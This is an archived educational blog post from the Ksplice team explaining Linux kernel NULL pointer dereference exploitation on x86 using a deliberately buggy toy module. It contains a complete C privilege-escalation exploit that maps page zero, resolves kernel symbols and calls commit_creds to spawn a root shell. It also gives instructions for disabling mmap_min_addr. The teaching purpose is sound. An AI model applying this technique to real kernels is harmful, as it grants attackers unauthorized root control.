@@ -1,0 +1,331 @@
+# [Exploitation] 2010: "Much ado about NULL: Exploiting a kernel NULL dereference"
+
+« [Much ado about NULL:...](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/much_ado_about_null_an1) | [Main](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/) | [Dating is rough at...](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/dating_is_rough_at_the1) »
+
+### Much ado about NULL: Exploiting a kernel NULL dereference
+
+#### By nelhage on [Apr 13, 2010](#)
+
+[Last time](https://web.archive.org/web/20111104035831/http://blog.ksplice.com/2010/03/null-pointers-part-i/), we took a brief look at virtual memory and what a `NULL` pointer really means, as well as how we can use the `mmap(2)` function to map the `NULL` page so that we can safely use a `NULL` pointer. We think that it's important for developers and system administrators to be more knowledgeable about the attacks that black hats regularly use to take control of systems, and so, today, we're going to start from where we left off and go all the way to a working exploit for a `NULL` pointer dereference in a toy kernel module.
+
+A quick note: For the sake of simplicity, concreteness, and conciseness, this post, as well as the previous one, assumes Intel x86 hardware throughout. Most of the discussion should be applicable elsewhere, but I don't promise any of the details are the same.
+
+### `nullderef.ko`
+
+In order to allow you play along at home, I've prepared a trivial [kernel module](https://web.archive.org/web/20111104035831/http://en.wikipedia.org/wiki/Loadable_kernel_module) that will deliberately cause a `NULL` pointer derefence, so that you don't have to find a new exploit or run a known buggy kernel to get a `NULL` dereference to play with. I'd encourage you to [download the source](https://web.archive.org/web/20111104035831/http://github.com/nelhage/nullderef/tarball/blog-post) and follow along at home. If you're not familiar with building kernel modules, there are simple directions in the [README](https://web.archive.org/web/20111104035831/http://github.com/nelhage/nullderef/blob/blog-post/README). The module should work on just about any Linux kernel since 2.6.11.
+
+**Don't run this on a machine you care about** – it's deliberately buggy code, and will easily crash or destabilize the entire machine. If you want to follow along, I recommend spinning up a virtual machine for testing.
+
+While we'll be using this test module for demonstration, a real exploit would instead be based on a `NULL` pointer dereference somewhere in the core kernel (such as last year's [`sock_sendpage` vulnerability](https://web.archive.org/web/20111104035831/http://www.securityfocus.com/bid/36038)), which would allow an attacker to trigger a `NULL` pointer dereference -- much like the one this toy module triggers -- without having to load a module of their own or be root.
+
+If we build and load the `nullderef` module, and execute
+
+```
+echo 1 > /sys/kernel/debug/nullderef/null_read
+```
+
+our shell will crash, and we'll see something like the following on the console (on a physical console, out a serial port, or in `dmesg`):
+
+```
+BUG: unable to handle kernel NULL pointer dereference at 00000000
+
+IP: [<c5821001>] null_read_write+0x1/0x10 [nullderef]
+```
+
+### The kernel address space
+
+e We saw last time that we can map the `NULL` page in our own application. How does this help us with kernel `NULL` dereferences? Surely, if every application has its own address space and set of addresses, the core operating system itself must also have its own address space, where it and all of its code and data live, and mere user programs can't mess with it?
+
+For various reasons, that that's not quite how it works. It turns out that switching between address spaces is relatively expensive, and so to save on switching address spaces, the kernel is actually mapped into every process's address space, and the kernel just runs in the address space of whichever process was last executing.
+
+In order to prevent any random program from scribbling all over the kernel, the operating system makes use of a feature of the x86's virtual memory architecture called **memory protection**. At any moment, the processor knows whether it is executing code in user (unprivileged) mode or in kernel mode. In addition, every page in the virtual memory layout has a flag on it that specifies whether or not user code is allowed to access it. The OS can thus arrange things so that program code only ever runs in "user" mode, and configures virtual memory so that only code executing in "kernel" mode is allowed to read or write certain addresses. For instance, on most 32-bit Linux machines, in any process, the address `0xc0100000` refers to the start of the kernel's memory – but normal user code is not allowed to read or write it.
+
+[![A diagram of virtual memory and memory protection](https://web.archive.org/web/20111104035831im_/http://blogs.oracle.com/ksplice/resource/legacy/protmem-272x300.jpg)](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/resource/legacy/protmem.jpg)  
+A diagram of virtual memory and memory protection
+
+Since we have to prevent user code from arbitrarily changing privilege levels, how do we get into kernel mode? The answer is that there are a set of entry points in the kernel that expect to be callable from unprivileged code. The kernel registers these with the hardware, and the hardware has instructions that both switch to one of these entry points, and change to kernel mode. For our purposes, the most relevant entry point is the [system call](https://web.archive.org/web/20111104035831/http://en.wikipedia.org/wiki/System_call) handler. System calls are how programs ask the kernel to do things for them. For example, if a programs want to write from a file, it prepares a [file descriptor](https://web.archive.org/web/20111104035831/http://en.wikipedia.org/wiki/File_descriptor) referring to the file and a buffer containing the data to write. It places them in a specified location (usually in certain registers), along with the number referring to the `write(2)` system call, and then it triggers one of those entry points. The system call handler in the kernel then decodes the argument, does the write, and return to the calling program.
+
+This all has at least two important consequence for exploiting `NULL` pointer dereferences:
+
+First, since the kernel runs in the address space of a userspace process, we can map a page at `NULL` and control what data a `NULL` pointer dereference in the kernel sees, just like we could for our own process!
+
+Secondly, if we do somehow manage to get code executing in kernel mode, we don't need to do any trickery at all to get at the kernel's data structures. They're all there in our address space, protected only by the fact that we're not normally able to run code in kernel mode.
+
+We can demonstrate the first fact with the following program, which writes to the `null_read` file to force a kernel `NULL` dereference, but with the `NULL` page mapped, so that nothing goes wrong:
+
+(As in part I, you'll need to `echo 0 > /proc/sys/vm/mmap_min_addr` as root before trying this on any recent distribution's kernel. While `mmap_min_addr` does provide some protection against these exploits, attackers have in the past found numerous ways around this restriction. In a real exploit, an attacker would use one of those or find a new one, but for demonstration purposes it's easier to just turn it off as root.)
+
+```
+#include <sys/mman.h>
+#include <stdio.h>
+#include <fcntl.h>
+
+int main() {
+  mmap(0, 4096, PROT_READ|PROT_WRITE,
+       MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED, -1, 0);
+  int fd = open("/sys/kernel/debug/nullderef/null_read", O_WRONLY);
+  write(fd, "1", 1);
+  close(fd);
+
+  printf("Triggered a kernel NULL pointer dereference!\n");
+  return 0;
+}
+```
+
+Writing to that file will trigger a `NULL` pointer dereference by the `nullderef` kernel module, but because it runs in the same address space as the user process, the read proceeds fine and nothing goes wrong – no kernel oops. We've passed the first step to a working exploit.
+
+### Putting it together
+
+To put it all together, we'll use the other file that `nullderef` exports, `null_call`. Writing to that file causes the module to read a [function pointer](https://web.archive.org/web/20111104035831/http://en.wikipedia.org/wiki/Function_pointer) from address `0`, and then call through it. Since the Linux kernel uses function pointers essentially everywhere throughout its source, it's quite common that a `NULL` pointer dereference is, or can be easily turned into, a `NULL` function pointer dereference, so this is not totally unrealistic.
+
+So, if we just drop a function pointer of our own at address `0`, the kernel will call that function pointer **in kernel mode**, and suddenly we're executing our code in kernel mode, and we can do whatever we want to kernel memory.
+
+We could do anything we want with this access, but for now, we'll stick to just getting root privileges. In order to do so, we'll make use of two built-in kernel functions, `prepare_kernel_cred` and `commit_creds`. (We'll get their addresses out of the `/proc/kallsyms` file, which, as its name suggests, lists all kernel symbols with their addresses)
+
+`struct cred` is the basic unit of "credentials" that the kernel uses to keep track of what permissions a process has – what user it's running as, what groups it's in, any extra credentials it's been granted, and so on. `prepare_kernel_cred` will allocate and return a new `struct cred` with full privileges, intended for use by in-kernel daemons. `commit_cred` will then take the provided `struct cred`, and apply it to the current process, thereby giving us full permissions.
+
+Putting it together, we get:
+
+```
+#include <sys/mman.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <fcntl.h>
+
+struct cred;
+struct task_struct;
+
+typedef struct cred *(*prepare_kernel_cred_t)(struct task_struct *daemon)
+  __attribute__((regparm(3)));
+typedef int (*commit_creds_t)(struct cred *new)
+  __attribute__((regparm(3)));
+
+prepare_kernel_cred_t prepare_kernel_cred;
+commit_creds_t commit_creds;
+
+/* Find a kernel symbol in /proc/kallsyms */
+void *get_ksym(char *name) {
+    FILE *f = fopen("/proc/kallsyms", "rb");
+    char c, sym[512];
+    void *addr;
+    int ret;
+
+    while(fscanf(f, "%p %c %s\n", &addr, &c, sym) > 0)
+        if (!strcmp(sym, name))
+            return addr;
+    return NULL;
+}
+
+/* This function will be executed in kernel mode. */
+void get_root(void) {
+        commit_creds(prepare_kernel_cred(0));
+}
+
+int main() {
+  prepare_kernel_cred = get_ksym("prepare_kernel_cred");
+  commit_creds        = get_ksym("commit_creds");
+
+  if (!(prepare_kernel_cred && commit_creds)) {
+      fprintf(stderr, "Kernel symbols not found. "
+                      "Is your kernel older than 2.6.29?\n");
+  }
+
+  /* Put a pointer to our function at NULL */
+  mmap(0, 4096, PROT_READ|PROT_WRITE,
+       MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED, -1, 0);
+  void (**fn)(void) = NULL;
+  *fn = get_root;
+
+  /* Trigger the kernel */
+  int fd = open("/sys/kernel/debug/nullderef/null_call", O_WRONLY);
+  write(fd, "1", 1);
+  close(fd);
+
+  if (getuid() == 0) {
+      char *argv[] = {"/bin/sh", NULL};
+      execve("/bin/sh", argv, NULL);
+  }
+
+  fprintf(stderr, "Something went wrong?\n");
+  return 1;
+}
+```
+
+(`struct cred` is new as of kernel 2.6.29, so for older kernels, you'll need to use this [this version](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/resource/legacy/rootme-full.c), which uses an old trick based on pattern-matching to find the location of the current process's user id. Drop me an email or ask in a comment if you're curious about the details.)
+
+So, that's really all there is. A "production-strength" exploit might add lots of bells and whistles, but, there'd be nothing fundamentally different. `mmap_min_addr` offers some protection, but crackers and security researchers have [found ways around it](https://web.archive.org/web/20111104035831/http://blog.cr0.org/2009/06/bypassing-linux-null-pointer.html) [many times](https://web.archive.org/web/20111104035831/http://lkml.indiana.edu/hypermail/linux/kernel/0712.0/0874.html) [before](https://web.archive.org/web/20111104035831/https://bugzilla.redhat.com/show_bug.cgi?id=517830). It's possible the kernel developers have fixed it for good this time, but I wouldn't bet on it.
+
+One last note: Nothing in this post is a new technique or news to exploit authors. Every technique described here has been in active use for years. This post is intended to educate developers and system administrators about the attacks that are in regular use in the wild.
+
+« [Much ado about NULL:...](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/much_ado_about_null_an1) | [Main](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/) | [Dating is rough at...](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/dating_is_rough_at_the1) »
+
+Post a Comment:
+
+- Name:
+
+- E-Mail:
+
+- URL:
+
+- ☐ Notify me by email of new comments
+
+- ☐ Remember Information?
+
+- Your Comment:
+
+- HTML Syntax: NOT allowed
+
+- 
+
+- 
+
+##### About
+
+Tired of rebooting to update systems? So are we -- which is why we invented Ksplice, technology that lets you update the Linux kernel without rebooting. It's currently available as part of Oracle Linux Premier Support, Fedora, and Ubuntu desktop. This blog is our place to ramble about technical topics that we (and hopefully you) think are interesting.
+
+##### Search
+
+Enter search term:  
+
+Search filtering requires JavaScript
+
+##### Recent Posts
+
+- [The Ksplice Pointer Challenge](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/the_ksplice_pointer_challenge)
+- [Strace -- The Sysadmin's Microscope](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/strace_the_sysadmin_s_microscope)
+- [Learning by doing: Writing your own traceroute in 8 easy steps](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/learning_by_doing_writing_your)
+- [Building Filesystems the Way You Build Web Apps](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/building_filesystems_the_way_you)
+- [Attack of the Cosmic Rays!](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/attack_of_the_cosmic_rays1)
+- [Dating is rough at the transport layer](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/dating_is_rough_at_the1)
+- [Much ado about NULL: Exploiting a kernel NULL dereference](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/much_ado_about_null_exploiting1)
+- [Much ado about NULL: An introduction to virtual memory](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/much_ado_about_null_an1)
+- [The 1st International Longest Tweet Contest](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/the_1st_international_longest_tweet)
+- [Hello from a libc-free world! (Part 1)](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/entry/hello_from_a_libc_free)
+
+##### Top Tags
+
+- [6.828](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/6.828)
+- [array](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/array)
+- [assembly](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/assembly)
+- [c](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/c)
+- [challenge](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/challenge)
+- [code](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/code)
+- [comic](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/comic)
+- [compression](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/compression)
+- [contest](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/contest)
+- [dating](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/dating)
+- [debugging](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/debugging)
+- [diy](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/diy)
+- [ecc](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/ecc)
+- [elf](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/elf)
+- [filesystems](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/filesystems)
+- [fixlink](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/fixlink)
+- [fuse](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/fuse)
+- [gcc](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/gcc)
+- [hello-world](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/hello-world)
+- [hiring](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/hiring)
+- [intern-army](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/intern-army)
+- [intro](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/intro)
+- [kernel](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/kernel)
+- [ksplice](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/ksplice)
+- [libc](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/libc)
+- [linux](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/linux)
+- [megatwit](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/megatwit)
+- [memory](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/memory)
+- [mit](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/mit)
+- [mmap](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/mmap)
+- [networking](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/networking)
+- [null](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/null)
+- [objdump](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/objdump)
+- [pointer](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/pointer)
+- [productivity](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/productivity)
+- [python](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/python)
+- [ram](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/ram)
+- [security](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/security)
+- [sipb](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/sipb)
+- [strace](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/strace)
+- [superhero](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/superhero)
+- [sysadmin](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/sysadmin)
+- [system-administration](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/system-administration)
+- [system-calls](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/system-calls)
+- [tcp](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/tcp)
+- [traceroute](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/traceroute)
+- [twitter](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/twitter)
+- [unix](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/tags/unix)
+
+##### Categories
+
+- [Ksplice](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/Ksplice)
+- [Oracle](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/Oracle)
+- [Personal](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/Personal)
+- [computer-architecture](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/computer-architecture)
+- [databases](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/databases)
+- [essays](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/essays)
+- [fun](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/fun)
+- [networking](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/networking)
+- [programming](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/programming)
+- [security](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/security)
+- [system-administration](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/system-administration)
+- [uncategorized](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/category/uncategorized)
+
+##### Archives
+
+|  |  |  |  |  |  |  |
+|----|----|----|----|----|----|----|
+| [«](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/date/201110) November 2011 |  |  |  |  |  |  |
+| Sun | Mon | Tue | Wed | Thu | Fri | Sat |
+|  |  | 1 | 2 | 3 | 4 | 5 |
+| 6 | 7 | 8 | 9 | 10 | 11 | 12 |
+| 13 | 14 | 15 | 16 | 17 | 18 | 19 |
+| 20 | 21 | 22 | 23 | 24 | 25 | 26 |
+| 27 | 28 | 29 | 30 |  |  |  |
+|  |  |  |  |  |  |  |
+| [Today](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/) |  |  |  |  |  |  |
+
+##### Bookmarks
+
+- [Oracle Linux](https://web.archive.org/web/20111104035831/http://oracle.com/linux)
+- [Oracle Linux Support](https://web.archive.org/web/20111104035831/http://www.oracle.com/us/technologies/linux/support-439829.html)
+- [Oracle Linux on OTN](https://web.archive.org/web/20111104035831/http://www.oracle.com/technetwork/linux/index.html)
+
+##### Menu
+
+- [Blogs Home](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/)
+- [Weblog](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/)
+- [Login](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/roller-ui/login-redirect.rol)
+
+##### Feeds
+
+**RSS**
+
+- [All](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss)
+- [/Ksplice](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2FKsplice)
+- [/Oracle](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2FOracle)
+- [/Personal](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2FPersonal)
+- [/computer-architecture](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fcomputer-architecture)
+- [/databases](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fdatabases)
+- [/essays](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fessays)
+- [/fun](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Ffun)
+- [/networking](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fnetworking)
+- [/programming](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fprogramming)
+- [/security](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fsecurity)
+- [/system-administration](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Fsystem-administration)
+- [/uncategorized](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/rss?cat=%2Funcategorized)
+- [Comments](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/comments/rss)
+
+**Atom**
+
+- [All](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom)
+- [/Ksplice](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2FKsplice)
+- [/Oracle](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2FOracle)
+- [/Personal](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2FPersonal)
+- [/computer-architecture](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fcomputer-architecture)
+- [/databases](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fdatabases)
+- [/essays](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fessays)
+- [/fun](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Ffun)
+- [/networking](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fnetworking)
+- [/programming](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fprogramming)
+- [/security](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fsecurity)
+- [/system-administration](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Fsystem-administration)
+- [/uncategorized](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/entries/atom?cat=%2Funcategorized)
+- [Comments](https://web.archive.org/web/20111104035831/http://blogs.oracle.com/ksplice/feed/comments/atom)
